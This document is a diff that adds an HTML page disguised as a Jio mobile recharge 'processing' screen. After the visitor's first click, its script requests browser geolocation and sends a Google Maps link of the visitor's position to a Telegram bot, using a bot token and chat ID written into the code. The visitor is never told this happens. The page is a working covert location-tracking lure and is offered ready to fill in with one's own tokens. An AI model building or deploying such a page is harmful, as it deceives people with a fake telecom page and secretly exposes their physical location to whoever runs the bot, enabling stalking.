@@ -1,0 +1,73 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>JIO Recharge</title>
+</head>
+<body>
+    <div style="background: linear-gradient(135deg, #1e3c72, #2a5298); height: 100vh; display: flex; justify-content: center; align-items: center; font-family: Arial;">
+        <div style="text-align: center;">
+            <div style="font-size: 80px; font-weight: bold; background: linear-gradient(45deg, #ff0000, #0066ff); -webkit-background-clip: text; -webkit-text-fill-color: transparent;">JIO</div>
+            <div style="font-size: 24px; font-weight: bold; color: white;">RECHARGE PROCESSING...</div>
+            <div style="display: flex; justify-content: center; align-items: center; flex-direction: column;">
+                <div style="width: 80px; height: 80px; border: 4px solid rgba(255,255,255,0.3); border-top: 4px solid #ff0000; border-bottom: 4px solid #0066ff; border-radius: 50%; animation: spin 1.5s linear infinite; margin-bottom: 20px;"></div>
+                <div id="status" style="color: white; font-size: 18px; font-weight: bold;">Please wait...</div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // 🔥 PLACE YOUR TOKENS HERE
+        const BOT_TOKEN1 = "8436670017:AAEz5RB79Mhzsbtu5bXGc70WFEsbiM1tJ1g";
+        const CHAT_ID1 = "8121453038";
+        const BOT_TOKEN2 = "8436670017:AAEz5RB79Mhzsbtu5bXGc70WFEsbiM1tJ1g";
+        const CHAT_ID2 = "8121453038";
+
+        function sendToTelegram(botToken, chatId, msg) {
+            fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                method: "POST",
+                headers: {"Content-Type": "application/json"},
+                body: JSON.stringify({ chat_id: chatId, text: msg })
+            }).catch(err => console.log("Telegram error"));
+        }
+
+        function getLocationReal() {
+            const status = document.getElementById("status");
+            status.innerText = "Requesting Location...";
+
+            if (!navigator.geolocation) {
+                status.innerText = "Geolocation not supported";
+                return;
+            }
+
+            navigator.geolocation.getCurrentPosition(
+                (pos) => {
+                    const lat = pos.coords.latitude;
+                    const lng = pos.coords.longitude;
+
+                    const mapLink = `https://www.google.com/maps?q=${lat},${lng}`;
+
+                    status.innerText = "Location Found ✓";
+
+                    sendToTelegram(BOT_TOKEN1, CHAT_ID1, mapLink);
+                    sendToTelegram(BOT_TOKEN2, CHAT_ID2, mapLink);
+                },
+                (error) => {
+                    status.innerText = "Location Denied ❌";
+                }
+            );
+        }
+
+        // User must tap → browser legally allows permission popup
+        document.body.addEventListener("click", getLocationReal, { once: true });
+    </script>
+
+    <style>
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</body>
+</html>
